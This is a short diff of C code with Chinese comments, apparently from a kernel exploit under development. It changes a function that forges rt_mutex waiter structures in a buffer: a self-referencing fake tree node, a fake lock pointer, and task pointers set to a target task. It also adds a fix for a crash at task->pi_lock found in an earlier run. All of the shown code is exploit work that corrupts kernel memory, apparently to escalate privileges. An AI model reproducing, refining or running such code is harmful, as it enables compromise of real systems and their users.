@@ -2917,9 +2917,13 @@ static void stamp_waiter(void)
                 *(uint64_t *)(buf + 0x40) = _fk;              /* lock->waiters.rb_leftmost */
                 *(uint64_t *)(buf + 0xA0) = _fk;              /* fake.pc 自指（黑、parent=self） */
                 *(uint64_t *)(buf + 0xD8) = _bufa + 0x28UL;   /* fake+0x38 = fake.lock = 真锁 */
-                *(uint64_t *)(buf + 0xD0) = (uint64_t)g_task; /* ★ fake+0x30 = fake.task = g_task */
-                { char _cbC[128]; snprintf(_cbC, sizeof _cbC, "lm-fake2b lmost=%llx task=%llx lock=%llx",
+                *(uint64_t *)(buf + 0xD0) = (uint64_t)g_task; /* fake+0x30 = fake.task */
+                /* ★A636: KP2090 证明收尾唤醒用的是 **waiter->task(buf+0xB0)**，不是假节点的 task：
+                 * fault=0x8c8(=task->pi_lock) 且 task=NULL。直接给 waiter->task 也填真 task。*/
+                *(uint64_t *)(buf + 0xB0) = (uint64_t)g_task; /* ★ waiter.task = g_task */
+                { char _cbC[128]; snprintf(_cbC, sizeof _cbC, "lm-fake2b lmost=%llx ftask=%llx wtask=%llx lock=%llx",
                     (unsigned long long)_fk, (unsigned long long)g_task,
+                    (unsigned long long)(uint64_t)g_task,
                     (unsigned long long)(_bufa + 0x28UL)); mark(_cbC); }
             }
         }
